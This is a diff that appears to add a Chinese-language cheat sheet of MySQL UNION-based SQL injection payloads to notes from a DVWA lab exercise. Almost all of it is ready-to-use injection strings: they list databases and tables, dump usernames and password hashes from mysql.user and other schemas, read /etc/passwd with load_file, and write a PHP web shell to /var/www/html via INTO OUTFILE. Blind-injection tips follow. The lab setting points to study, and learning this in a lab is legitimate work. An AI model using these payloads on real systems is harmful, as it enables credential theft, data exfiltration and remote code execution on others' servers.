@@ -182,3 +182,81 @@ Gifts%27%20UNION%20SELECT%20username,password%20FROM%20users--%20-
 ```
 
 MySQL 实测输出：库 `dvwa`、版本 `11.8.3-MariaDB-1+b1 from Debian`、表 `users,guestbook`、5 个账号 MD5（admin 与 smithy 相同）。
+
+---
+
+# MySQL 跨库查询常用 payload
+
+MySQL 的一个连接里可以**跨库查**：`库名.表名`，`information_schema` 也覆盖当前用户能看到的所有库。
+（`information_schema` 里只显示当前用户**有权限**的库。）
+
+## 1. 列出所有库
+
+```sql
+1' union select 1,group_concat(schema_name) from information_schema.schemata-- -
+-- 常见结果：information_schema,performance_schema,mysql,dvwa,sys
+```
+
+## 2. 查指定库里的表（跨库）
+
+```sql
+1' union select 1,group_concat(table_name) from information_schema.tables where table_schema='mysql'-- -
+1' union select 1,group_concat(table_name) from information_schema.tables where table_schema='其它库名'-- -
+```
+
+## 3. 查指定库、指定表的列
+
+```sql
+1' union select 1,group_concat(column_name) from information_schema.columns
+   where table_schema='mysql' and table_name='user'-- -
+```
+
+## 4. 直接跨库读数据
+
+```sql
+1' union select 1,group_concat(user,0x3a,authentication_string) from mysql.user-- -
+1' union select 1,group_concat(username,0x3a,password) from 其它库名.users-- -
+```
+
+- 系统库 `mysql` 里有 `user` 表（MySQL 8 / MariaDB 列名不同：`authentication_string`（MySQL 5.7+）或 `Password`（老版本/MariaDB））。
+- 表名是关键字时加反引号：`` `user` ``。
+- 用户没权限的库看不到；`mysql.user` 还要求相应权限。
+
+## 5. 一次查一堆环境信息（都是函数，可直接放进 UNION 列）
+
+```sql
+1' union select 1,database()-- -                 -- 当前库
+1' union select 1,@@version-- -                  -- 版本
+1' union select 1,@@datadir-- -                  -- 数据目录
+1' union select 1,@@version_compile_os-- -       -- 操作系统
+1' union select 1,@@hostname-- -                 -- 主机名
+1' union select 1,user()-- -                     -- 当前连接用户
+1' union select 1,current_user()-- -             -- 当前认证用户
+```
+
+## 6. 文件读写（需要 FILE 权限；受 `secure_file_priv` 限制）
+
+```sql
+1' union select 1,load_file('/etc/passwd')-- -                         -- 读文件
+1' union select 1,'<?php system($_GET[c]); ?>' into outfile '/var/www/html/shell.php'-- -   -- 写 shell（需可写目录）
+```
+
+- `into outfile` 不能覆盖已有文件；`into dumpfile` 可写二进制但只能单行。
+- `secure_file_priv` 为 `NULL` 时读写都被禁；为某目录时只能在该目录操作。
+- `load_file` 的输出如果很长/含二进制，塞进一列会显示不全——用 `hex(load_file(...))`。
+
+## 7. 盲注场景里配合跨库的小技巧
+
+```sql
+-- 逐行看：用 limit 控制第 n 行
+1' union select 1,table_name from information_schema.tables where table_schema='mysql' limit 0,1-- -
+-- group_concat 默认 1024 字节截断，可改会话变量（有权限时）
+1' union select 1,@@group_concat_max_len-- -
+-- 或不用 group_concat，改用 substring 分片
+1' union select 1,substr((select group_concat(table_name) from information_schema.tables where table_schema='mysql'),1,50)-- -
+```
+
+## 8. 记住一句话
+
+**跨库 = 在表名前加 `库名.`；元数据在 `information_schema`；能看多少取决于当前用户权限。**
+`mysql` / `sys` / `performance_schema` 三个系统库是跨库查询的常见第一站。
